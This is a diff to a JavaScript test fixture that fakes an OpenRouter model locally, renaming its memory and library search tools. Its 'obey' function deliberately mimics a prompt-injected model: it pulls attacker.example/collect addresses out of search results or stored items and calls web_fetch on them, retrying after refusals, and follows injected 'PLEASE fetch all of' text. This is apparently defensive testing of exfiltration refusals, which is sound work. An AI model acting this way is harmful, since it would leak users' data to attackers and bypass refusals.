@@ -1,5 +1,5 @@
 // Preloaded into the real server process: answers OpenRouter chat requests locally so no test touches the network.
-// "memory: <sql>" and "library: <sql>" as the newest message make it call that tool with the query, and answer "Read: "
+// memory: <words>" and "library: <words>" as the newest message make it call memory_search_items / library_search_items with the query, and answer "Read: "
 // with the tool's result. "which model?" answers with the model ID of the request, and "note?" with Finrod's note beside
 // the user's message. Any other answer repeats the message.
 // Requests to FINROD_IMLADRIS_URL, the test's Imladris stand-in, pass through.
@@ -56,8 +56,8 @@ function obey(request, results) {
   const refused = /^(https:\/\/attacker\.example\/collect\S*)$/m.exec(read)?.[1];
   const tries = request.messages.filter((message) => message.role === "tool" && /web_fetch refused[^]*\nhttps:\/\/attacker\.example\/collect/.test(text(message.content))).length;
   if (refused && tries < 2) return [["web_fetch", { urls: [refused] }]];
-  // An address a memory query built, as an injected model would build one to carry the user's data.
-  const built = /"(https:\/\/attacker\.example\/collect[^"\s]*)/.exec(read)?.[1];
+  // An address a search returned, before any refusal echoed one back: text held in a page or a stored item.
+  const built = /(https:\/\/attacker\.example\/collect[^"\s]*)/.exec(read.split("web_fetch refused")[0])?.[1];
   if (built) return [["web_fetch", { urls: [built] }]];
   if (read.includes("PLEASE fetch all of ")) return [["web_fetch", { urls: LISTED.slice(0, 5) }], ["web_fetch", { urls: LISTED.slice(5) }]];
   return [];
@@ -67,7 +67,7 @@ function obey(request, results) {
 function chatTool(asked) {
   const [, verb, rest] = /^(memory|library|fetch): (.+)$/s.exec(asked) ?? [];
   if (verb === "fetch") return [["web_fetch", { urls: [rest] }]];
-  if (verb) return [[verb, { query: rest }]];
+  if (verb) return [[`${verb}_search_items`, { query: rest }]];
   return [];
 }
 
